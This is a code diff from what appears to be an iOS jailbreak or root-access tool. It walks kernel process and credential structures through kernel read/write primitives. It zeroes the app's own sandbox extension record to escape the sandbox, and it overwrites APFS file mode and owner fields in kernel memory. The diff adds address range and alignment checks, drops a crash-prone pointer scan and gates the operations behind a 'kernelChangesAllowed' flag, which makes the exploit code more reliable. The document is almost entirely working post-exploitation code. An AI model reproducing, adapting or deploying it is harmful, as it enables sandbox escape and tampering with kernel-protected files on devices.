@@ -140,6 +140,12 @@ static BOOL RPKFailMessage(NSString * _Nullable * _Nullable error, NSString *mes
     return NO;
 }
 
+static BOOL RPKRequireKernelChanges(BOOL kernelChangesAllowed, NSString **error) {
+    if (kernelChangesAllowed) return YES;
+    return RPKFailMessage(error,
+        @"kernel-changing operations are blocked for this unverified device/build");
+}
+
 static uint64_t RPKCanonicalize(uint64_t raw, unsigned bits) {
     if (bits != 39 && bits != 42) return 0;
     uint64_t mask = (UINT64_C(1) << bits) - 1;
@@ -157,38 +163,22 @@ static uint64_t RPKPointerForAccess(uint64_t raw, unsigned bits) {
 static BOOL RPKIsKernelPointer(uint64_t value, unsigned bits) {
     uint64_t canonical = RPKCanonicalize(value, bits);
     if (canonical == 0) return NO;
-    uint64_t top = canonical >> 32;
+    // Use the actual iOS 27 VA windows, not a broad canonical-looking band.
+    // In particular, 0xffffffc000000000 is below the A-series window and
+    // must never be passed to the socket carrier as a dereference candidate.
     if (bits == 39) {
-        return top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0);
+        return canonical >= UINT64_C(0xffffffdc00000000) &&
+            canonical <= UINT64_C(0xfffffffbffffffff);
     }
-    return top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
+    return canonical >= UINT64_C(0xfffffe0000000000) &&
+        canonical <= UINT64_C(0xfffffeffffffffff);
 }
 
-static uint64_t RPKDecodeSMRPointer(uint64_t raw, unsigned bits) {
-    if (bits == 39) {
-        uint64_t value = RPKCanonicalize(raw, bits);
-        const uint64_t smrBit = UINT64_C(2) << 37;
-        const uint64_t compact = UINT64_C(0xffffffffffffc000) & ~smrBit;
-        const uint64_t pointer = UINT64_C(0xffffffffffffffe0) & ~smrBit;
-        if ((value & smrBit) == 0) {
-            if (value) value = (value & compact) | smrBit;
-        } else {
-            value = (value & pointer) | smrBit;
-        }
-        return RPKCanonicalize(value, bits);
-    }
-    const uint64_t mask = (UINT64_C(1) << 42) - 1;
-    const uint64_t sign = UINT64_C(1) << 41;
-    uint64_t value = raw & mask;
-    if ((value & sign) == 0) {
-        if (!value) return 0;
-        value = (value & ~UINT64_C(0x3fff) & ~sign) | sign;
-    } else {
-        value &= ~UINT64_C(0x1f);
-    }
-    uint64_t canonical = RPKCanonicalize(value, bits);
-    const uint64_t tagMask = UINT64_C(0x0f00000000000000);
-    return (canonical & ~tagMask) | (raw & tagMask);
+static BOOL RPKIsKernelRange(uint64_t address, size_t size, unsigned bits) {
+    if (size == 0 || !RPKIsKernelPointer(address, bits)) return NO;
+    uint64_t last = 0;
+    if (__builtin_add_overflow(address, (uint64_t)size - 1, &last)) return NO;
+    return RPKIsKernelPointer(last, bits);
 }
 
 static BOOL RPKReadRaw(uint64_t address, void *out, size_t size) {
@@ -196,16 +186,21 @@ static BOOL RPKReadRaw(uint64_t address, void *out, size_t size) {
     return krw_kreadbuf(address, out, size) == KRWStatusOK;
 }
 
-static BOOL RPKReadU64(uint64_t address, uint64_t *value) {
-    return RPKReadRaw(address, value, sizeof(*value));
+static BOOL RPKReadRawChecked(uint64_t address, void *out, size_t size, unsigned bits) {
+    if (!RPKIsKernelRange(address, size, bits)) return NO;
+    return RPKReadRaw(address, out, size);
 }
 
-static BOOL RPKReadU32(uint64_t address, uint32_t *value) {
-    return RPKReadRaw(address, value, sizeof(*value));
+static BOOL RPKReadU64Checked(uint64_t address, unsigned bits, uint64_t *value) {
+    return RPKReadRawChecked(address, value, sizeof(*value), bits);
 }
 
-static BOOL RPKReadU16(uint64_t address, uint16_t *value) {
-    return RPKReadRaw(address, value, sizeof(*value));
+static BOOL RPKReadU32Checked(uint64_t address, unsigned bits, uint32_t *value) {
+    return RPKReadRawChecked(address, value, sizeof(*value), bits);
+}
+
+static BOOL RPKReadU16Checked(uint64_t address, unsigned bits, uint16_t *value) {
+    return RPKReadRawChecked(address, value, sizeof(*value), bits);
 }
 
 static BOOL RPKWriteRaw(uint64_t address, const void *bytes, size_t size) {
@@ -213,9 +208,15 @@ static BOOL RPKWriteRaw(uint64_t address, const void *bytes, size_t size) {
     return krw_kwritebuf(address, bytes, size) == KRWStatusOK;
 }
 
+static BOOL RPKWriteRawChecked(uint64_t address, const void *bytes, size_t size,
+                               unsigned bits) {
+    if (!RPKIsKernelRange(address, size, bits)) return NO;
+    return RPKWriteRaw(address, bytes, size);
+}
+
 static BOOL RPKReadPointer(uint64_t address, unsigned bits, uint64_t *out) {
     uint64_t raw = 0;
-    if (!RPKReadU64(address, &raw)) return NO;
+    if (!RPKReadU64Checked(address, bits, &raw)) return NO;
     uint64_t value = RPKPointerForAccess(raw, bits);
     if (!RPKIsKernelPointer(value, bits)) return NO;
     *out = value;
@@ -235,27 +236,28 @@ static BOOL RPKResolveProc(pid_t wanted, unsigned bits, uint64_t *procOut) {
     uint64_t descriptorAddress = RecPlayKernelPIDHashDescriptor();
     if (!descriptorAddress) return NO;
     uint64_t descriptor = 0;
-    if (!RPKReadU64(descriptorAddress, &descriptor)) return NO;
+    if (!RPKReadU64Checked(descriptorAddress, bits, &descriptor)) return NO;
     unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
     if (shift < 32 || shift > 63) return NO;
     uint64_t mask = UINT64_MAX >> shift;
     if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0) return NO;
     uint64_t table = RPKPointerForAccess(descriptor, bits);
-    if (!RPKIsKernelPointer(table, bits)) return NO;
+    if (!RPKIsKernelPointer(table, bits) || (table & 7) != 0) return NO;
     uint64_t index = RPKPIDHash((uint32_t)wanted) & (uint32_t)mask;
     uint64_t rawLink = 0;
-    if (!RPKReadU64(table + index * sizeof(uint64_t), &rawLink)) return NO;
+    if (!RPKReadU64Checked(table + index * sizeof(uint64_t), bits, &rawLink)) return NO;
     for (unsigned chain = 0; chain < 24 && rawLink; ++chain) {
         uint64_t link = RPKPointerForAccess(rawLink, bits);
-        if (!RPKIsKernelPointer(link, bits) || link < 0xa0) return NO;
+        if (!RPKIsKernelPointer(link, bits) || (link & 7) != 0 || link < 0xa0) return NO;
         uint64_t candidate = link - 0xa0;
+        if (!RPKIsKernelRange(candidate, 0x68, bits) || (candidate & 7) != 0) return NO;
         uint32_t pid = UINT32_MAX;
-        if (!RPKReadU32(candidate + 0x60, &pid)) return NO;
+        if (!RPKReadU32Checked(candidate + 0x60, bits, &pid)) return NO;
         if (pid == (uint32_t)wanted) {
             *procOut = candidate;
             return YES;
         }
-        if (!RPKReadU64(link, &rawLink)) return NO;
+        if (!RPKReadU64Checked(link, bits, &rawLink)) return NO;
     }
     return NO;
 }
@@ -264,78 +266,90 @@ static BOOL RPKFindOwnCredential(uint64_t proc, unsigned bits,
                                  uint64_t *procROOut, uint64_t *ucredOut,
                                  uint64_t *labelOut, uint64_t *sandboxOut,
                                  uint64_t *setOut) {
+    if ((proc & 7) != 0 || !RPKIsKernelRange(proc, 0x20, bits)) return NO;
     uint64_t procRO = 0;
-    if (!RPKReadPointer(proc + 0x18, bits, &procRO)) return NO;
-    uint64_t backref = 0;
-    if (!RPKReadPointer(procRO, bits, &backref)) return NO;
-    if (RPKCanonicalize(backref, bits) != RPKCanonicalize(proc, bits)) return NO;
-    uint32_t ownUID = (uint32_t)getuid();
-    for (uint32_t off = 0x10; off <= 0x40; off += 8) {
-        uint64_t raw = 0;
-        if (!RPKReadU64(procRO + off, &raw)) continue;
-        uint64_t candidates[2] = {
-            RPKDecodeSMRPointer(raw, bits),
-            RPKPointerForAccess(raw, bits),
-        };
-        for (unsigned i = 0; i < 2; ++i) {
-            uint64_t cred = candidates[i];
-            if (!RPKIsKernelPointer(cred, bits)) continue;
-            uint32_t uid = 0, ruid = 0;
-            if (!RPKReadU32(cred + 0x18, &uid) ||
-                !RPKReadU32(cred + 0x1c, &ruid)) continue;
-            if (uid != ownUID || ruid != ownUID) continue;
-            uint64_t label = 0, sandbox = 0, set = 0;
-            if (!RPKReadPointer(cred + 0x78, bits, &label)) continue;
-            if (!RPKReadPointer(label + 0x10, bits, &sandbox)) continue;
-            if (!RPKReadPointer(sandbox + 0x10, bits, &set)) continue;
-            if (procROOut) *procROOut = procRO;
-            if (ucredOut) *ucredOut = cred;
-            if (labelOut) *labelOut = label;
-            if (sandboxOut) *sandboxOut = sandbox;
-            if (setOut) *setOut = set;
-            return YES;
-        }
+    if (!RPKReadPointer(proc + 0x18, bits, &procRO) || (procRO & 7) != 0 ||
+        !RPKIsKernelRange(procRO, 0x38, bits)) {
+        return NO;
     }
-    return NO;
+    uint64_t backref = 0;
+    if (!RPKReadPointer(procRO, bits, &backref) || (backref & 7) != 0 ||
+        RPKCanonicalize(backref, bits) != RPKCanonicalize(proc, bits)) {
+        return NO;
+    }
+
+    // iOS 27 proc_ro keeps p_ucred at +0x30. Do not scan neighboring
+    // integers as pointers: doing so can panic the kernel before the real
+    // credential is reached. SMR_POINTER is a volatile pointer wrapper here,
+    // not the packed-array encoding used by kalloc_array_decode().
+    uint64_t raw = 0;
+    if (!RPKReadU64Checked(procRO + 0x30, bits, &raw) || raw == 0) return NO;
+    uint64_t cred = RPKPointerForAccess(raw, bits);
+    if (!RPKIsKernelRange(cred, 0x80, bits) || (cred & 7) != 0) return NO;
+
+    uint32_t ownUID = (uint32_t)getuid();
+    uint32_t uid = 0, ruid = 0;
+    if (!RPKReadU32Checked(cred + 0x18, bits, &uid) ||
+        !RPKReadU32Checked(cred + 0x1c, bits, &ruid) ||
+        uid != ownUID || ruid != ownUID) {
+        return NO;
+    }
+
+    uint64_t label = 0, sandbox = 0, set = 0;
+    if (!RPKReadPointer(cred + 0x78, bits, &label) || (label & 7) != 0) {
+        return NO;
+    }
+    if (!RPKReadPointer(label + 0x10, bits, &sandbox) || (sandbox & 7) != 0) {
+        return NO;
+    }
+    if (!RPKReadPointer(sandbox + 0x10, bits, &set) || (set & 7) != 0 ||
+        !RPKIsKernelRange(set, 9 * sizeof(uint64_t), bits)) {
+        return NO;
+    }
+    if (procROOut) *procROOut = procRO;
+    if (ucredOut) *ucredOut = cred;
+    if (labelOut) *labelOut = label;
+    if (sandboxOut) *sandboxOut = sandbox;
+    if (setOut) *setOut = set;
+    return YES;
 }
 
 static BOOL RPKFindSandboxRecord(uint64_t set, unsigned bits, const char *path,
                                  uint64_t *recordOut) {
     const uint64_t wanted = strlen(path);
-    if (wanted == 0 || wanted >= PATH_MAX) return NO;
+    if (wanted == 0 || wanted >= PATH_MAX ||
+        !RPKIsKernelRange(set, 9 * sizeof(uint64_t), bits)) return NO;
     for (unsigned bucket = 0; bucket < 9; ++bucket) {
         uint64_t rawNode = 0;
-        if (!RPKReadU64(set + bucket * sizeof(uint64_t), &rawNode)) return NO;
+        if (!RPKReadU64Checked(set + bucket * sizeof(uint64_t), bits, &rawNode)) return NO;
         uint64_t node = RPKPointerForAccess(rawNode, bits);
         for (unsigned n = 0; node && n < 4096; ++n) {
-            if (!RPKIsKernelPointer(node, bits)) break;
+            if (!RPKIsKernelRange(node, 0x10, bits) || (node & 7) != 0) break;
             uint64_t rawRecord = 0;
-            if (!RPKReadU64(node + 8, &rawRecord)) return NO;
+            if (!RPKReadU64Checked(node + 8, bits, &rawRecord)) return NO;
             uint64_t record = RPKPointerForAccess(rawRecord, bits);
             for (unsigned e = 0; record && e < 4096; ++e) {
-                if (!RPKIsKernelPointer(record, bits)) break;
+                if (!RPKIsKernelRange(record, 0x50, bits) || (record & 7) != 0) break;
                 uint8_t type = 0xff;
                 uint64_t rawPath = 0, length = 0;
-                if (!RPKReadRaw(record + 0x36, &type, sizeof(type)) ||
-                    !RPKReadU64(record + 0x40, &rawPath) ||
-                    !RPKReadU64(record + 0x48, &length)) return NO;
+                if (!RPKReadRawChecked(record + 0x36, &type, sizeof(type), bits) ||
+                    !RPKReadU64Checked(record + 0x40, bits, &rawPath) ||
+                    !RPKReadU64Checked(record + 0x48, bits, &length)) return NO;
                 if (type == 0 && length == wanted) {
                     uint64_t pathAddress = RPKPointerForAccess(rawPath, bits);
-                    if (RPKIsKernelPointer(pathAddress, bits)) {
-                        char stored[PATH_MAX] = {0};
-                        if (RPKReadRaw(pathAddress, stored, (size_t)wanted) &&
-                            memcmp(stored, path, (size_t)wanted) == 0) {
-                            *recordOut = record;
-                            return YES;
-                        }
+                    char stored[PATH_MAX] = {0};
+                    if (RPKReadRawChecked(pathAddress, stored, (size_t)wanted, bits) &&
+                        memcmp(stored, path, (size_t)wanted) == 0) {
+                        *recordOut = record;
+                        return YES;
                     }
                 }
                 uint64_t rawNext = 0;
-                if (!RPKReadU64(record, &rawNext)) return NO;
+                if (!RPKReadU64Checked(record, bits, &rawNext)) return NO;
                 record = RPKPointerForAccess(rawNext, bits);
             }
             uint64_t rawNextNode = 0;
-            if (!RPKReadU64(node, &rawNextNode)) return NO;
+            if (!RPKReadU64Checked(node, bits, &rawNextNode)) return NO;
             node = RPKPointerForAccess(rawNextNode, bits);
         }
     }
@@ -363,12 +377,15 @@ static void RPKStandardPath(NSString *input, char *out, size_t outSize) {
     while (length > 1 && out[length - 1] == '/') out[--length] = '\0';
 }
 
-static BOOL RPKClearSandboxRecordLength(uint64_t record, NSString **error) {
+static BOOL RPKClearSandboxRecordLength(uint64_t record, unsigned bits, NSString **error) {
+    if (!RPKIsKernelRange(record, 0x50, bits) || (record & 7) != 0) {
+        return RPKFailMessage(error, @"некорректный адрес sandbox-записи");
+    }
     const uint64_t zero = 0;
     for (int attempt = 0; attempt < 6; ++attempt) {
-        if (RPKWriteRaw(record + 0x48, &zero, sizeof(zero))) {
+        if (RPKWriteRawChecked(record + 0x48, &zero, sizeof(zero), bits)) {
             uint64_t check = UINT64_MAX;
-            if (RPKReadU64(record + 0x48, &check) && check == 0) return YES;
+            if (RPKReadU64Checked(record + 0x48, bits, &check) && check == 0) return YES;
         }
         usleep(150 * 1000);
     }
@@ -377,51 +394,55 @@ static BOOL RPKClearSandboxRecordLength(uint64_t record, NSString **error) {
 
 static BOOL RPKFSNodeForDescriptor(int fd, const struct stat *expected,
                                    uint64_t *fsnodeOut, NSString **error) {
+    if (!RPKIsKernelRange(gRPKProc, 0x100, gRPKVABits)) {
+        return RPKFailMessage(error, @"некорректный адрес proc для смены прав");
+    }
     uint32_t count = 0;
-    if (!RPKReadU32(gRPKProc + 0xe4, &count) || (int32_t)count <= fd || count > 0x400000) {
+    if (!RPKReadU32Checked(gRPKProc + 0xe4, gRPKVABits, &count) ||
+        (int32_t)count <= fd || count > 0x400000) {
         return RPKFailMessage(error, @"таблица fd процесса недоступна для смены прав");
     }
     uint64_t rawTable = 0, rawFile = 0, rawGlob = 0, rawVnode = 0, rawFS = 0;
-    if (!RPKReadU64(gRPKProc + 0xf8, &rawTable)) {
+    if (!RPKReadU64Checked(gRPKProc + 0xf8, gRPKVABits, &rawTable)) {
         return RPKFailMessage(error, @"fd_ofiles не прочитан");
     }
     uint64_t table = RPKPointerForAccess(rawTable, gRPKVABits);
-    if (!RPKIsKernelPointer(table, gRPKVABits)) {
+    if (!RPKIsKernelRange(table, sizeof(uint64_t), gRPKVABits) || (table & 7) != 0) {
         return RPKFailMessage(error, @"fd_ofiles не указатель ядра");
     }
-    if (!RPKReadU64(table + (uint64_t)fd * sizeof(uint64_t), &rawFile)) {
+    if (!RPKReadU64Checked(table + (uint64_t)fd * sizeof(uint64_t), gRPKVABits, &rawFile)) {
         return RPKFailMessage(error, @"fileproc не прочитан");
     }
     uint64_t fileproc = RPKPointerForAccess(rawFile, gRPKVABits);
-    if (!RPKIsKernelPointer(fileproc, gRPKVABits)) {
+    if (!RPKIsKernelRange(fileproc, 0x18, gRPKVABits) || (fileproc & 7) != 0) {
         return RPKFailMessage(error, @"fileproc не указатель ядра");
     }
-    if (!RPKReadU64(fileproc + 0x10, &rawGlob)) {
+    if (!RPKReadU64Checked(fileproc + 0x10, gRPKVABits, &rawGlob)) {
         return RPKFailMessage(error, @"fp_glob не прочитан");
     }
     uint64_t glob = RPKPointerForAccess(rawGlob, gRPKVABits);
-    if (!RPKIsKernelPointer(glob, gRPKVABits)) {
+    if (!RPKIsKernelRange(glob, 0x40, gRPKVABits) || (glob & 7) != 0) {
         return RPKFailMessage(error, @"fp_glob не указатель ядра");
     }
-    if (!RPKReadU64(glob + 0x38, &rawVnode)) {
+    if (!RPKReadU64Checked(glob + 0x38, gRPKVABits, &rawVnode)) {
         return RPKFailMessage(error, @"vnode не прочитан");
     }
     uint64_t vnode = RPKPointerForAccess(rawVnode, gRPKVABits);
-    if (!RPKIsKernelPointer(vnode, gRPKVABits)) {
+    if (!RPKIsKernelRange(vnode, 0xe8, gRPKVABits) || (vnode & 7) != 0) {
         return RPKFailMessage(error, @"vnode не указатель ядра");
     }
-    if (!RPKReadU64(vnode + 0xe0, &rawFS)) {
+    if (!RPKReadU64Checked(vnode + 0xe0, gRPKVABits, &rawFS)) {
         return RPKFailMessage(error, @"APFS fsnode не прочитан");
     }
     uint64_t fsnode = RPKPointerForAccess(rawFS, gRPKVABits);
-    if (!RPKIsKernelPointer(fsnode, gRPKVABits)) {
+    if (!RPKIsKernelRange(fsnode, 0x90, gRPKVABits) || (fsnode & 7) != 0) {
         return RPKFailMessage(error, @"APFS fsnode не указатель ядра");
     }
     uint64_t ino = 0, owner = 0;
     uint16_t mode = 0;
-    if (!RPKReadU64(fsnode + 0x08, &ino) ||
-        !RPKReadU64(fsnode + 0x80, &owner) ||
-        !RPKReadU16(fsnode + 0x88, &mode)) {
+    if (!RPKReadU64Checked(fsnode + 0x08, gRPKVABits, &ino) ||
+        !RPKReadU64Checked(fsnode + 0x80, gRPKVABits, &owner) ||
+        !RPKReadU16Checked(fsnode + 0x88, gRPKVABits, &mode)) {
         return RPKFailMessage(error, @"APFS fsnode не читается");
     }
     uint32_t uid = (uint32_t)owner;
@@ -468,7 +489,7 @@ static BOOL RPKSetFSNodeMode(NSString *path, uint16_t newMode, NSString **error)
     if (fd < 0) return NO;
     close(fd);
     uint16_t mode = newMode;
-    if (!RPKWriteRaw(fsnode + 0x88, &mode, sizeof(mode))) {
+    if (!RPKWriteRawChecked(fsnode + 0x88, &mode, sizeof(mode), gRPKVABits)) {
         return RPKFailMessage(error, [NSString stringWithFormat:@"kwrite(mode %@): %@", path, krw_last_error()]);
     }
     struct stat after;
@@ -512,7 +533,8 @@ static void RPKCleanupRootWriteState(void) {
     gRPKRootWriteActive = NO;
 }
 
-static BOOL RPKEnsureVarJB(NSString **error) {
+static BOOL RPKEnsureVarJB(BOOL kernelChangesAllowed, NSString **error) {
+    if (!RPKRequireKernelChanges(kernelChangesAllowed, error)) return NO;
     NSString *jbPath = @"/private/var/jb";
     struct stat st;
     if (lstat(jbPath.fileSystemRepresentation, &st) == 0) {
@@ -556,6 +578,12 @@ static BOOL RPKEnsureVarJB(NSString **error) {
 }
 
 BOOL RPKBeginRootFileWrite(NSString * _Nullable * _Nullable errorMessage) {
+    return RPKBeginRootFileWriteAuthorized(NO, errorMessage);
+}
+
+BOOL RPKBeginRootFileWriteAuthorized(BOOL kernelChangesAllowed,
+                                     NSString * _Nullable * _Nullable errorMessage) {
+    if (!RPKRequireKernelChanges(kernelChangesAllowed, errorMessage)) return NO;
     NSString *error = nil;
     if (gRPKRootWriteActive) return YES;
     gRPKInfo = @"";
@@ -574,7 +602,7 @@ BOOL RPKBeginRootFileWrite(NSString * _Nullable * _Nullable errorMessage) {
     gRPKProc = selfProc;
     gRPKVABits = bits;
     if (gRPKVarTokenHeld) {
-        if (!RPKEnsureVarJB(&error)) {
+        if (!RPKEnsureVarJB(kernelChangesAllowed, &error)) {
             RPKRestoreSavedModes();
             gRPKProc = 0;
             return RPKFailMessage(errorMessage, error ?: @"не удалось подготовить /var/jb");
@@ -625,7 +653,7 @@ BOOL RPKBeginRootFileWrite(NSString * _Nullable * _Nullable errorMessage) {
         gRPKProc = 0;
         return RPKFailMessage(errorMessage, @"своё sandbox-расширение не найдено в kernel-таблице");
     }
-    if (!RPKClearSandboxRecordLength(record, &error)) {
+    if (!RPKClearSandboxRecordLength(record, bits, &error)) {
         releaseFn(ownHandle);
         gRPKProc = 0;
         return RPKFailMessage(errorMessage, error ?: @"не удалось открыть sandbox");
@@ -661,7 +689,7 @@ BOOL RPKBeginRootFileWrite(NSString * _Nullable * _Nullable errorMessage) {
     }
     close(probe);
     unlink("/private/var/mobile/.recplay_sbx_probe");
-    if (!RPKEnsureVarJB(&error)) {
+    if (!RPKEnsureVarJB(kernelChangesAllowed, &error)) {
         RPKCleanupRootWriteState();
         gRPKProc = 0;
         return RPKFailMessage(errorMessage, error ?: @"не удалось подготовить /var/jb");
@@ -693,6 +721,13 @@ NSString *RPKRootFileWriteInfo(void) {
 
 BOOL RPKSetFileOwner(NSString *path, uint32_t uid, uint32_t gid,
                      NSString * _Nullable * _Nullable errorMessage) {
+    return RPKSetFileOwnerAuthorized(path, uid, gid, NO, errorMessage);
+}
+
+BOOL RPKSetFileOwnerAuthorized(NSString *path, uint32_t uid, uint32_t gid,
+                               BOOL kernelChangesAllowed,
+                               NSString * _Nullable * _Nullable errorMessage) {
+    if (!RPKRequireKernelChanges(kernelChangesAllowed, errorMessage)) return NO;
     if (!gRPKProc) {
         return RPKFailMessage(errorMessage, @"доступ к /var/jb не открыт");
     }
@@ -703,7 +738,7 @@ BOOL RPKSetFileOwner(NSString *path, uint32_t uid, uint32_t gid,
     if (fd < 0) return NO;
     close(fd);
     uint64_t owner = (uint64_t)uid | ((uint64_t)gid << 32);
-    if (!RPKWriteRaw(fsnode + 0x80, &owner, sizeof(owner))) {
+    if (!RPKWriteRawChecked(fsnode + 0x80, &owner, sizeof(owner), gRPKVABits)) {
         return RPKFailMessage(errorMessage, [NSString stringWithFormat:
             @"kwrite(owner %@): %@", path, krw_last_error()]);
     }
